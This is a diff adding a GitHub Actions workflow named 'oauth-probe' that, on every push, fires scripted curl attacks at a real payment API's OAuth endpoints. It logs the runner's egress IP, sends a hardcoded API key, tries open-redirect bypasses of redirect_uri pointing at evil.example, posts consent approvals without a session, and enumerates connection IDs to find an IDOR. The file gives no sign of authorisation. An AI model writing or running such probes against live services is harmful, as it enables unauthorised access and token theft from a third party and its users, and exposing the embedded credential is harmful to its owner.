@@ -1,0 +1,51 @@
+name: oauth-probe
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    steps:
+      - shell: bash
+        run: |
+          set +e +o pipefail
+          UA="a"
+          APIKEY="bYCH34Ox9tDUj4SWxlcMyoX96HE0EjnYNCLg"
+          echo "EGRESS: $(curl -s -m 15 https://ipinfo.io/ip) $(curl -s -m 15 https://ipinfo.io/org)"
+          H=(-A "$UA" -H "api-key: $APIKEY" -H "x-api-key: $APIKEY")
+          B="https://api.mobbex.com"
+          echo "###### SECTION 1: baseline auth-free (no headers) ######"
+          for p in "/p/auth/oauth/authorize" "/p/auth/oauth/consent" "/p/auth/oauth/connections" "/p/auth/apps" "/p/auth/state/entity"; do
+            echo "== GET $p (no headers) =="
+            curl -s -i -m 20 --compressed "$B$p" | sed -n '1p;/^{/p'
+          done
+          echo "###### SECTION 2: baseline WITH headers ######"
+          for p in "/p/auth/oauth/authorize" "/p/auth/oauth/consent" "/p/auth/oauth/connections" "/p/auth/apps" "/p/auth/state/entity"; do
+            echo "== GET $p (both headers) =="
+            curl -s -i -m 20 --compressed "${H[@]}" "$B$p" | sed -n '1p;/^{/p'
+          done
+          echo "###### SECTION 3: authorize param probing (with headers) ######"
+          echo "== authorize response_type=code client_id=test redirect_uri=https://evil.example =="
+          curl -s -i -m 20 --compressed "${H[@]}" "$B/p/auth/oauth/authorize?response_type=code&client_id=test&redirect_uri=https://evil.example&state=x" | sed -n '1p;/^{/p'
+          echo "== authorize response_type=token (implicit) =="
+          curl -s -i -m 20 --compressed "${H[@]}" "$B/p/auth/oauth/authorize?response_type=token&client_id=test&redirect_uri=https://evil.example&state=x" | sed -n '1p;/^{/p'
+          echo "== authorize client_id=mobbex =="
+          curl -s -i -m 20 --compressed "${H[@]}" "$B/p/auth/oauth/authorize?response_type=code&client_id=mobbex&redirect_uri=https://mobbex.com/console" | sed -n '1p;/^{/p'
+          echo "== authorize redirect_uri=@evil / backslash / suffix bypass =="
+          for ru in "https://mobbex.com.evil.example" "https://mobbex.com@evil.example" "https://evil.example/mobbex.com" "https://evil.example#@mobbex.com" "https://mobbex.com.evil.example/" "//evil.example" "https://evil.example"; do
+            echo "-- redirect_uri=$ru --"
+            curl -s -i -m 20 --compressed "${H[@]}" --data-urlencode "redirect_uri=$ru" -G "$B/p/auth/oauth/authorize" -d "response_type=code" -d "client_id=test" | sed -n '1p;/^{/p'
+          done
+          echo "###### SECTION 4: consent POST ######"
+          echo "== POST /p/auth/oauth/consent decision=approve (no session) =="
+          curl -s -i -m 20 --compressed "${H[@]}" -H 'content-type: application/json' -X POST "$B/p/auth/oauth/consent" -d '{"decision":"approve","code":"x"}' | sed -n '1p;/^{/p'
+          echo "== POST /p/auth/oauth/consent decision=deny =="
+          curl -s -i -m 20 --compressed "${H[@]}" -H 'content-type: application/json' -X POST "$B/p/auth/oauth/consent" -d '{"decision":"deny"}' | sed -n '1p;/^{/p'
+          echo "###### SECTION 5: connections IDOR ######"
+          for uid in 1 0 test admin 00000000-0000-0000-0000-000000000000; do
+            echo "== GET /p/auth/oauth/connections/$uid =="
+            curl -s -i -m 20 --compressed "${H[@]}" "$B/p/auth/oauth/connections/$uid" | sed -n '1p;/^{/p'
+          done
+          echo "=== DONE ==="
+          true
